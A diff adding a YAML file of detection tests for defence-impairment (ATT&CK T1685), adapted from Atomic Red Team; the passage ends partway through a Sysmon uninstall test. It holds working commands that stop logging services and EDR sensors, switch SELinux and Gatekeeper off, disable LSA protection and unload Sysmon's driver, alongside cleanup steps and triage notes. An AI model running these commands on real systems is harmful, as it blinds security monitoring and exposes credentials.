@@ -1,0 +1,3839 @@
+attack_technique: T1685
+display_name: Disable or Modify Tools
+tactics:
+  - defense-impairment
+description: |
+  Adversaries stop, weaken or blind security tools: antivirus and EDR services and settings, AMSI, ETW providers, Sysmon, audit and logging daemons, cloud threat detection, and operating-system protections such as LSA protection, HVCI, SELinux and Gatekeeper. Some changes are loud (stopping a service), others quietly cut telemetry (removing an ETW provider, throttling an agent's network traffic, blocking its cloud names).
+
+  Tamper protection in modern EDR products refuses many of these changes; a refused change is itself a useful result. The changes are also visible to tools that are not the target, so correlate across sources.
+defenses:
+  - Turning on and centrally enforcing tamper protection in the EDR product.
+  - Alerting when an agent stops reporting, as well as on the specific changes.
+  - Restricting local administrator rights, since most of these changes need them.
+tests:
+  - id: 749d73e7-adfb-442b-b4de-ce11e4a7350e
+    name: systemd-journald stopped
+    description: Stops the systemd journal service with systemctl. Journald is socket-activated, so systemd may start
+      it again on the next log message; the stop itself is what detections look for.
+    source:
+      type: art
+      art_guid: c3a377f9-1203-4454-aa35-9d391d34768f
+      art_name: Disable journal logging via systemctl utility
+      changes: 'Cleanup starts journald and checks it is running (ART also re-enables it, which is not needed: journald
+        is static); the exit code of the stop is the success check.'
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: command -v systemctl >/dev/null 2>&1 && systemctl is-active --quiet systemd-journald
+        shell: sh
+        description: systemd-journald is running
+    execute:
+      shell: sh
+      command: |
+        sudo systemctl stop systemd-journald || exit 1
+    success_criteria: systemctl stops systemd-journald without errors.
+    cleanup:
+      shell: sh
+      command: sudo systemctl start systemd-journald
+      verify: systemctl is-active --quiet systemd-journald
+    analyst_notes:
+      triage: systemctl stop systemd-journald (auditd execve); a gap in the journal.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 7a349477-14dc-4311-9300-3e7acb19bcdf
+    name: Journal storage turned off in journald.conf
+    description: Changes journald.conf so the journal stores nothing (Storage=none). It takes effect when journald
+      restarts.
+    source:
+      type: art
+      art_guid: 12e5551c-8d5c-408e-b3e4-63f53b03379f
+      art_name: Disable journal logging via sed utility
+      changes: Each file is backed up first and restored byte for byte afterwards ; files that do not exist are skipped
+        instead of failing; success checks the marker line was written; ART's sed only matches an uncommented Storage=auto
+        line, but the default file has the line commented out (#Storage=auto), so ART changes nothing; this version
+        sets Storage=none whether the line is commented or missing; cleanup restarts journald so the restored file
+        applies.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: '[ -f /etc/systemd/journald.conf ]'
+        shell: sh
+        description: /etc/systemd/journald.conf exists
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        B=/var/tmp/simtest-cfgbak-journald
+        rm -rf "$B"; mkdir -p "$B" || exit 1
+        for f in /etc/systemd/journald.conf; do [ -f "$f" ] && cp -p "$f" "$B/$(echo "$f" | tr / _)" && echo "$f" >> "$B/saved"; done
+        [ -s "$B/saved" ] || { echo "none of the files exist" >&2; exit 1; }
+        if grep -Eq "^#?Storage=" /etc/systemd/journald.conf; then sudo sed -i -E "s/^#?Storage=.*/Storage=none/" /etc/systemd/journald.conf; else echo "Storage=none" | sudo tee -a /etc/systemd/journald.conf >/dev/null; fi
+        grep -q "^Storage=none" /etc/systemd/journald.conf || exit 1
+    success_criteria: journald.conf contains Storage=none.
+    cleanup:
+      shell: sh
+      command: |
+        B=/var/tmp/simtest-cfgbak-journald
+        [ -f "$B/saved" ] || exit 0
+        while read -r f; do cp -p "$B/$(echo "$f" | tr / _)" "$f"; done < "$B/saved"
+        systemctl restart systemd-journald
+      verify: |
+        B=/var/tmp/simtest-cfgbak-journald
+        [ -f "$B/saved" ] || exit 0
+        while read -r f; do cmp -s "$B/$(echo "$f" | tr / _)" "$f" || exit 1; done < "$B/saved"
+        rm -rf "$B"
+    analyst_notes:
+      triage: Writes to audit or logging configuration files (auditd file watches on /etc/audit, /etc/rsyslog*, /etc/syslog-ng;
+        file integrity monitoring). Specifically /etc/systemd/journald.conf.
+      false_positives: Configuration management and package upgrades.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: d601480d-8271-476b-8afa-3bff3e19e8fd
+    name: rsyslog stopped and disabled
+    description: Stops and disables the rsyslog service, so syslog messages are no longer written or forwarded.
+    source:
+      type: art
+      art_guid: 4ce786f8-e601-44b5-bfae-9ebb15a7d1c8
+      art_name: Disable syslog
+      changes: The service's running and enabled state are recorded first and put back exactly (ART always starts
+        and enables it, or has no cleanup); skipped where the service is not installed; success checks it stopped;
+        ART takes the commands as inputs, which made the cleanup depend on matching inputs; they are written out here.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: command -v systemctl >/dev/null 2>&1 && systemctl list-unit-files rsyslog.service >/dev/null 2>&1 &&
+          systemctl list-unit-files rsyslog.service | grep -q rsyslog
+        shell: sh
+        description: systemd is used and the rsyslog service is installed
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        { systemctl is-active rsyslog >/dev/null 2>&1 && echo active || echo inactive; systemctl is-enabled rsyslog 2>/dev/null || echo disabled; } > /var/tmp/simtest-svc-rsyslog
+        systemctl stop rsyslog || exit 1
+        systemctl disable rsyslog 2>/dev/null
+        ! systemctl is-active --quiet rsyslog
+    success_criteria: rsyslog is no longer running.
+    cleanup:
+      shell: sh
+      command: |
+        [ -f /var/tmp/simtest-svc-rsyslog ] || exit 0
+        [ "$(sed -n 2p /var/tmp/simtest-svc-rsyslog)" = enabled ] && systemctl enable rsyslog 2>/dev/null
+        [ "$(sed -n 1p /var/tmp/simtest-svc-rsyslog)" = active ] && systemctl start rsyslog
+        true
+      verify: |
+        [ -f /var/tmp/simtest-svc-rsyslog ] || exit 0
+        if [ "$(sed -n 1p /var/tmp/simtest-svc-rsyslog)" = active ]; then systemctl is-active --quiet rsyslog || exit 1; fi
+        rm -f /var/tmp/simtest-svc-rsyslog
+    analyst_notes:
+      triage: systemctl stop/disable of rsyslog (auditd execve, shell history); the agent going silent in its console.
+      false_positives: Package upgrades and administrators restarting services.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: c30a76d8-610c-47e7-aeea-79aa515353fe
+    name: syslogd stopped and disabled (FreeBSD-style)
+    description: Stops syslogd and disables it in rc.conf with sysrc, as on FreeBSD-based appliances.
+    source:
+      type: art
+      art_guid: db9de996-441e-4ae0-947b-61b6871e2fdf
+      art_name: Disable syslog (freebsd)
+      changes: The previous rc.conf setting is recorded and put back (ART always sets YES); skipped where sysrc is
+        missing; success checks syslogd stopped.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: command -v sysrc >/dev/null 2>&1 && service syslogd status >/dev/null 2>&1
+        shell: sh
+        description: sysrc exists and syslogd is running (FreeBSD)
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        sysrc -n syslogd_enable > /var/tmp/simtest-syslogd-enable 2>/dev/null || echo YES > /var/tmp/simtest-syslogd-enable
+        service syslogd stop || exit 1
+        sysrc syslogd_enable="NO" || exit 1
+        ! service syslogd status >/dev/null 2>&1
+    success_criteria: syslogd is stopped and disabled in rc.conf.
+    cleanup:
+      shell: sh
+      command: |
+        [ -f /var/tmp/simtest-syslogd-enable ] || exit 0
+        sysrc syslogd_enable="$(cat /var/tmp/simtest-syslogd-enable)"
+        service syslogd start
+      verify: |
+        [ -f /var/tmp/simtest-syslogd-enable ] || exit 0
+        service syslogd status >/dev/null 2>&1 && [ "$(sysrc -n syslogd_enable)" = "$(cat /var/tmp/simtest-syslogd-enable)" ] && rm -f /var/tmp/simtest-syslogd-enable
+    analyst_notes:
+      triage: service syslogd stop or sysrc syslogd_enable=NO in shell history.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 7abe465c-e6c3-4cc8-a1ba-f10136b8f04e
+    name: Carbon Black EDR (cbdaemon) stopped and disabled on Linux
+    description: Stops and disables the Carbon Black EDR (Cb Response) sensor daemon.
+    source:
+      type: art
+      art_guid: ae8943f7-0f8d-44de-962d-fbc2e2f03eb8
+      art_name: Disable Cb Response
+      changes: The service's running and enabled state are recorded first and put back exactly (ART always starts
+        and enables it, or has no cleanup); skipped where the service is not installed; success checks it stopped;
+        ART only handles CentOS 6 and 7 by release number and has no cleanup; this version uses systemctl on any systemd
+        distribution.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: command -v systemctl >/dev/null 2>&1 && systemctl list-unit-files cbdaemon.service >/dev/null 2>&1
+          && systemctl list-unit-files cbdaemon.service | grep -q cbdaemon
+        shell: sh
+        description: systemd is used and the cbdaemon service is installed
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        { systemctl is-active cbdaemon >/dev/null 2>&1 && echo active || echo inactive; systemctl is-enabled cbdaemon 2>/dev/null || echo disabled; } > /var/tmp/simtest-svc-cbdaemon
+        systemctl stop cbdaemon || exit 1
+        systemctl disable cbdaemon 2>/dev/null
+        ! systemctl is-active --quiet cbdaemon
+    success_criteria: cbdaemon is no longer running.
+    cleanup:
+      shell: sh
+      command: |
+        [ -f /var/tmp/simtest-svc-cbdaemon ] || exit 0
+        [ "$(sed -n 2p /var/tmp/simtest-svc-cbdaemon)" = enabled ] && systemctl enable cbdaemon 2>/dev/null
+        [ "$(sed -n 1p /var/tmp/simtest-svc-cbdaemon)" = active ] && systemctl start cbdaemon
+        true
+      verify: |
+        [ -f /var/tmp/simtest-svc-cbdaemon ] || exit 0
+        if [ "$(sed -n 1p /var/tmp/simtest-svc-cbdaemon)" = active ]; then systemctl is-active --quiet cbdaemon || exit 1; fi
+        rm -f /var/tmp/simtest-svc-cbdaemon
+    analyst_notes:
+      triage: cbdaemon stopping; the sensor going offline in the Carbon Black console.
+      false_positives: Package upgrades and administrators restarting services.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: a625a03e-5525-4616-98ea-7e938288eaf0
+    name: SELinux switched to permissive mode
+    description: Switches SELinux from enforcing to permissive with setenforce 0, so its policy is logged but no longer
+      enforced.
+    source:
+      type: art
+      art_guid: fc225f36-9279-4c39-b3f9-5141ab74f8d8
+      art_name: Disable SELinux
+      changes: Skipped unless SELinux is enforcing (ART fails or does nothing otherwise); success reads the mode back;
+        cleanup is verified.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: command -v getenforce >/dev/null 2>&1 && [ "$(getenforce)" = "Enforcing" ]
+        shell: sh
+        description: SELinux is installed and enforcing
+    execute:
+      shell: sh
+      command: |
+        setenforce 0 || exit 1
+        [ "$(getenforce)" = "Permissive" ] || exit 1
+    success_criteria: getenforce reports Permissive.
+    cleanup:
+      shell: sh
+      command: setenforce 1
+      verify: '[ "$(getenforce)" = "Enforcing" ]'
+    analyst_notes:
+      triage: setenforce 0 (auditd MAC_STATUS records); AVC denials stopping.
+      false_positives: Administrators troubleshooting SELinux denials.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: fcafcf61-07e3-4ca7-a790-afdb5aec7cc3
+    name: CrowdStrike Falcon sensor stopped and disabled on Linux
+    description: Stops and disables the CrowdStrike Falcon sensor service. With uninstall and tamper protection on,
+      Falcon refuses, which shows protection works.
+    source:
+      type: art
+      art_guid: 828a1278-81cc-4802-96ab-188bf29ca77d
+      art_name: Stop Crowdstrike Falcon on Linux
+      changes: The service's running and enabled state are recorded first and put back exactly (ART always starts
+        and enables it, or has no cleanup); skipped where the service is not installed; success checks it stopped.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: command -v systemctl >/dev/null 2>&1 && systemctl list-unit-files falcon-sensor.service >/dev/null
+          2>&1 && systemctl list-unit-files falcon-sensor.service | grep -q falcon-sensor
+        shell: sh
+        description: systemd is used and the falcon-sensor service is installed
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        { systemctl is-active falcon-sensor >/dev/null 2>&1 && echo active || echo inactive; systemctl is-enabled falcon-sensor 2>/dev/null || echo disabled; } > /var/tmp/simtest-svc-falcon-sensor
+        systemctl stop falcon-sensor || exit 1
+        systemctl disable falcon-sensor 2>/dev/null
+        ! systemctl is-active --quiet falcon-sensor
+    success_criteria: falcon-sensor is no longer running.
+    cleanup:
+      shell: sh
+      command: |
+        [ -f /var/tmp/simtest-svc-falcon-sensor ] || exit 0
+        [ "$(sed -n 2p /var/tmp/simtest-svc-falcon-sensor)" = enabled ] && systemctl enable falcon-sensor 2>/dev/null
+        [ "$(sed -n 1p /var/tmp/simtest-svc-falcon-sensor)" = active ] && systemctl start falcon-sensor
+        true
+      verify: |
+        [ -f /var/tmp/simtest-svc-falcon-sensor ] || exit 0
+        if [ "$(sed -n 1p /var/tmp/simtest-svc-falcon-sensor)" = active ]; then systemctl is-active --quiet falcon-sensor || exit 1; fi
+        rm -f /var/tmp/simtest-svc-falcon-sensor
+    analyst_notes:
+      triage: falcon-sensor stopping; Falcon's own tamper alerts; the host going offline in the Falcon console.
+      false_positives: Package upgrades and administrators restarting services.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: d39b2a4f-cd71-471a-b428-97718a7f5019
+    name: Carbon Black daemons unloaded on macOS
+    description: Unloads the Carbon Black EDR launch daemons with launchctl.
+    source:
+      type: art
+      art_guid: 8fba7766-2d11-4b4a-979a-1e3d9cc9a88c
+      art_name: Disable Carbon Black Response
+      changes: Only plists that exist and are loaded are touched, and exactly those are loaded again afterwards; skipped
+        where the product is not installed; success checks launchd no longer lists them.
+    platforms:
+      - macos
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: for p in "/Library/LaunchDaemons/com.carbonblack.daemon.plist" "/Library/LaunchDaemons/com.carbonblack.defense.daemon.plist";
+          do [ -f "$p" ] && exit 0; done; exit 1
+        shell: sh
+        description: The product's launch daemon plist is installed
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        : > /var/tmp/simtest-launchd-unloaded
+        for p in "/Library/LaunchDaemons/com.carbonblack.daemon.plist" "/Library/LaunchDaemons/com.carbonblack.defense.daemon.plist"; do
+          [ -f "$p" ] || continue
+          label=$(/usr/libexec/PlistBuddy -c "Print :Label" "$p" 2>/dev/null) || continue
+          launchctl list "$label" >/dev/null 2>&1 || continue
+          sudo launchctl unload "$p" || exit 1
+          echo "$p $label" >> /var/tmp/simtest-launchd-unloaded
+          ! launchctl list "$label" >/dev/null 2>&1 || exit 1
+        done
+        [ -s /var/tmp/simtest-launchd-unloaded ] || { echo "nothing was loaded to unload" >&2; exit 1; }
+    success_criteria: Each loaded daemon is unloaded.
+    cleanup:
+      shell: sh
+      command: |
+        [ -f /var/tmp/simtest-launchd-unloaded ] || exit 0
+        while read -r p label; do sudo launchctl load -w "$p"; done < /var/tmp/simtest-launchd-unloaded
+      verify: |
+        [ -f /var/tmp/simtest-launchd-unloaded ] || exit 0
+        while read -r p label; do launchctl list "$label" >/dev/null 2>&1 || exit 1; done < /var/tmp/simtest-launchd-unloaded
+        rm -f /var/tmp/simtest-launchd-unloaded
+    analyst_notes:
+      triage: Carbon Black sensors going offline. Endpoint Security exec events for launchctl unload against security
+        product plists.
+      false_positives: Product upgrades unload and reload their own daemons.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: ea181fde-e128-4fc7-ad23-347facea2474
+    name: Little Snitch daemon unloaded on macOS
+    description: Unloads the Little Snitch firewall daemon with launchctl.
+    source:
+      type: art
+      art_guid: 62155dd8-bb3d-4f32-b31c-6532ff3ac6a3
+      art_name: Disable LittleSnitch
+      changes: Only plists that exist and are loaded are touched, and exactly those are loaded again afterwards; skipped
+        where the product is not installed; success checks launchd no longer lists them.
+    platforms:
+      - macos
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: for p in "/Library/LaunchDaemons/at.obdev.littlesnitchd.plist"; do [ -f "$p" ] && exit 0; done; exit
+          1
+        shell: sh
+        description: The product's launch daemon plist is installed
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        : > /var/tmp/simtest-launchd-unloaded
+        for p in "/Library/LaunchDaemons/at.obdev.littlesnitchd.plist"; do
+          [ -f "$p" ] || continue
+          label=$(/usr/libexec/PlistBuddy -c "Print :Label" "$p" 2>/dev/null) || continue
+          launchctl list "$label" >/dev/null 2>&1 || continue
+          sudo launchctl unload "$p" || exit 1
+          echo "$p $label" >> /var/tmp/simtest-launchd-unloaded
+          ! launchctl list "$label" >/dev/null 2>&1 || exit 1
+        done
+        [ -s /var/tmp/simtest-launchd-unloaded ] || { echo "nothing was loaded to unload" >&2; exit 1; }
+    success_criteria: Each loaded daemon is unloaded.
+    cleanup:
+      shell: sh
+      command: |
+        [ -f /var/tmp/simtest-launchd-unloaded ] || exit 0
+        while read -r p label; do sudo launchctl load -w "$p"; done < /var/tmp/simtest-launchd-unloaded
+      verify: |
+        [ -f /var/tmp/simtest-launchd-unloaded ] || exit 0
+        while read -r p label; do launchctl list "$label" >/dev/null 2>&1 || exit 1; done < /var/tmp/simtest-launchd-unloaded
+        rm -f /var/tmp/simtest-launchd-unloaded
+    analyst_notes:
+      triage: Little Snitch stopping. Endpoint Security exec events for launchctl unload against security product
+        plists.
+      false_positives: Product upgrades unload and reload their own daemons.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: b8091f9b-5193-4157-ad4a-437e4e07927e
+    name: Cisco Umbrella roaming client unloaded on macOS
+    description: Unloads the Cisco Umbrella (OpenDNS) roaming client configuration updater with launchctl.
+    source:
+      type: art
+      art_guid: 07f43b33-1e15-4e99-be70-bc094157c849
+      art_name: Disable OpenDNS Umbrella
+      changes: Only plists that exist and are loaded are touched, and exactly those are loaded again afterwards; skipped
+        where the product is not installed; success checks launchd no longer lists them.
+    platforms:
+      - macos
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: for p in "/Library/LaunchDaemons/com.opendns.osx.RoamingClientConfigUpdater.plist"; do [ -f "$p" ]
+          && exit 0; done; exit 1
+        shell: sh
+        description: The product's launch daemon plist is installed
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        : > /var/tmp/simtest-launchd-unloaded
+        for p in "/Library/LaunchDaemons/com.opendns.osx.RoamingClientConfigUpdater.plist"; do
+          [ -f "$p" ] || continue
+          label=$(/usr/libexec/PlistBuddy -c "Print :Label" "$p" 2>/dev/null) || continue
+          launchctl list "$label" >/dev/null 2>&1 || continue
+          sudo launchctl unload "$p" || exit 1
+          echo "$p $label" >> /var/tmp/simtest-launchd-unloaded
+          ! launchctl list "$label" >/dev/null 2>&1 || exit 1
+        done
+        [ -s /var/tmp/simtest-launchd-unloaded ] || { echo "nothing was loaded to unload" >&2; exit 1; }
+    success_criteria: Each loaded daemon is unloaded.
+    cleanup:
+      shell: sh
+      command: |
+        [ -f /var/tmp/simtest-launchd-unloaded ] || exit 0
+        while read -r p label; do sudo launchctl load -w "$p"; done < /var/tmp/simtest-launchd-unloaded
+      verify: |
+        [ -f /var/tmp/simtest-launchd-unloaded ] || exit 0
+        while read -r p label; do launchctl list "$label" >/dev/null 2>&1 || exit 1; done < /var/tmp/simtest-launchd-unloaded
+        rm -f /var/tmp/simtest-launchd-unloaded
+    analyst_notes:
+      triage: The Umbrella client stopping; DNS no longer going through Umbrella. Endpoint Security exec events for
+        launchctl unload against security product plists.
+      false_positives: Product upgrades unload and reload their own daemons.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: df9703fb-cc6b-40ec-9085-30f2fc5950d9
+    name: Gatekeeper turned off with spctl
+    description: Turns Gatekeeper's app assessment off with spctl --master-disable. On macOS 15 and later the change
+      also needs confirmation in System Settings, so the command alone may not take effect.
+    source:
+      type: art
+      art_guid: 2a821573-fb3f-4e71-92c3-daac7432f053
+      art_name: Disable macOS Gatekeeper
+      changes: The previous state is recorded and only turned back on if it was on; success reads the state back (on
+        macOS 15 that reveals the change needs user confirmation); cleanup is verified.
+    platforms:
+      - macos
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        spctl --status > /var/tmp/simtest-gatekeeper 2>&1
+        sudo spctl --master-disable || exit 1
+        spctl --status 2>&1 | grep -q "assessments disabled" || { echo "Gatekeeper is still on (macOS 15+ needs confirmation in System Settings)" >&2; exit 1; }
+    success_criteria: spctl --status reports assessments disabled.
+    cleanup:
+      shell: sh
+      command: grep -q "assessments enabled" /var/tmp/simtest-gatekeeper 2>/dev/null && sudo spctl --master-enable;
+        true
+      verify: |
+        [ -f /var/tmp/simtest-gatekeeper ] || exit 0
+        if grep -q "assessments enabled" /var/tmp/simtest-gatekeeper; then spctl --status 2>&1 | grep -q "assessments enabled" || exit 1; fi
+        rm -f /var/tmp/simtest-gatekeeper
+    analyst_notes:
+      triage: spctl --master-disable (Endpoint Security exec events); the syspolicyd configuration changing.
+      false_positives: Developers sometimes turn Gatekeeper off.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 17e2b686-bbd7-45a7-8e8b-3378a61a9256
+    name: CrowdStrike Falcon daemons unloaded on macOS
+    description: Unloads the CrowdStrike Falcon launch daemons with launchctl. Falcon's own protection normally refuses,
+      which shows protection works.
+    source:
+      type: art
+      art_guid: b3e7510c-2d4c-4249-a33f-591a2bc83eef
+      art_name: Stop and unload Crowdstrike Falcon on macOS
+      changes: Only plists that exist and are loaded are touched, and exactly those are loaded again afterwards; skipped
+        where the product is not installed; success checks launchd no longer lists them.
+    platforms:
+      - macos
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: for p in "/Library/LaunchDaemons/com.crowdstrike.falcond.plist" "/Library/LaunchDaemons/com.crowdstrike.userdaemon.plist";
+          do [ -f "$p" ] && exit 0; done; exit 1
+        shell: sh
+        description: The product's launch daemon plist is installed
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        : > /var/tmp/simtest-launchd-unloaded
+        for p in "/Library/LaunchDaemons/com.crowdstrike.falcond.plist" "/Library/LaunchDaemons/com.crowdstrike.userdaemon.plist"; do
+          [ -f "$p" ] || continue
+          label=$(/usr/libexec/PlistBuddy -c "Print :Label" "$p" 2>/dev/null) || continue
+          launchctl list "$label" >/dev/null 2>&1 || continue
+          sudo launchctl unload "$p" || exit 1
+          echo "$p $label" >> /var/tmp/simtest-launchd-unloaded
+          ! launchctl list "$label" >/dev/null 2>&1 || exit 1
+        done
+        [ -s /var/tmp/simtest-launchd-unloaded ] || { echo "nothing was loaded to unload" >&2; exit 1; }
+    success_criteria: Each loaded daemon is unloaded.
+    cleanup:
+      shell: sh
+      command: |
+        [ -f /var/tmp/simtest-launchd-unloaded ] || exit 0
+        while read -r p label; do sudo launchctl load -w "$p"; done < /var/tmp/simtest-launchd-unloaded
+      verify: |
+        [ -f /var/tmp/simtest-launchd-unloaded ] || exit 0
+        while read -r p label; do launchctl list "$label" >/dev/null 2>&1 || exit 1; done < /var/tmp/simtest-launchd-unloaded
+        rm -f /var/tmp/simtest-launchd-unloaded
+    analyst_notes:
+      triage: Falcon tamper alerts; the host going offline in the Falcon console. Endpoint Security exec events for
+        launchctl unload against security product plists.
+      false_positives: Product upgrades unload and reload their own daemons.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 936de2b3-26da-4c9b-85fb-ea19b12aec92
+    name: LSA protection turned off (RunAsPPL = 0)
+    description: Sets RunAsPPL to 0, so LSASS no longer runs as a protected process after the next reboot and credential-dumping
+      tools can open it.
+    source:
+      type: art
+      art_guid: 40075d5f-3a70-4c66-9125-f72bee87247d
+      art_name: Windows Disable LSA Protection
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the exit code is the success check.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\SYSTEM\CurrentControlSet\Control\LSA
+        value: RunAsPPL
+    execute:
+      shell: cmd
+      command: |
+        reg add HKLM\SYSTEM\CurrentControlSet\Control\LSA /v RunAsPPL /t REG_DWORD /d 0 /f
+    success_criteria: reg.exe sets RunAsPPL to 0 and exits 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Registry writes to Control\Lsa\RunAsPPL (Sysmon 13); with UEFI lock on, the change has no effect and
+        LSA logs event 12 at boot.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: b1a76d47-967e-41ea-9afc-e2651a97282c
+    name: Sysmon filter driver unloaded with fltmc
+    description: Unloads Sysmon's minifilter driver with fltmc unload, so Sysmon stops seeing file, registry and process
+      events while its service keeps running.
+    source:
+      type: art
+      art_guid: 811b3e76-c41b-430c-ac0d-e2380bfaa164
+      art_name: Unload Sysmon Filter Driver
+      changes: Skipped unless Sysmon is installed (ART downloads and installs Sysmon if missing); cleanup loads the
+        driver again with fltmc load instead of uninstalling and reinstalling Sysmon, which would reset its configuration;
+        success and cleanup check the filter list.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      sysmon_driver:
+        description: Sysmon driver name.
+        type: string
+        default: SysmonDrv
+    dependencies:
+      - check: if ((Get-Service Sysmon, Sysmon64 -ErrorAction SilentlyContinue) -and (fltmc.exe filters | Select-String
+          SysmonDrv)) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Sysmon is installed and its SysmonDrv filter driver is loaded
+    execute:
+      shell: powershell
+      command: |
+        fltmc.exe unload #{sysmon_driver}
+        if ($LASTEXITCODE -ne 0) { Write-Error "fltmc unload failed"; exit 1 }
+        if (fltmc.exe filters | Select-String "#{sysmon_driver}") { Write-Error "the driver is still loaded"; exit 1 }
+    success_criteria: SysmonDrv no longer appears in fltmc filters.
+    cleanup:
+      shell: powershell
+      command: 'fltmc.exe load #{sysmon_driver} | Out-Null'
+      verify: if (fltmc.exe filters | Select-String "#{sysmon_driver}") { exit 0 } else { exit 1 }
+    analyst_notes:
+      triage: fltmc unload commands; Sysmon event 255 or a stop in Sysmon events; Security 4672/4673 for the load-driver
+        privilege.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: f92a93bb-1486-406d-b172-37f28ce186ad
+    name: Sysmon uninstalled
+    description: Uninstalls Sysmon with sysmon -u. Cleanup reinstalls it from a copy of the binary taken before the
+      uninstall and puts its configuration back from a registry export, then checks the rules match.
+    source:
+      type: art
+      art_guid: a316fb2e-5344-470d-91c1-23e15c374edc
+      art_name: Uninstall Sysmon
+      changes: Skipped unless Sysmon is installed (ART downloads it); the Sysmon binary and its configuration (the
+        SysmonDrv Parameters registry key) are saved first, because sysmon -u deletes both and ART's reinstall uses
+        the default configuration; success checks the service is gone; cleanup checks the service is back and its
+        rules match.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if ((Get-Service Sysmon, Sysmon64 -ErrorAction SilentlyContinue) -and (fltmc.exe filters | Select-String
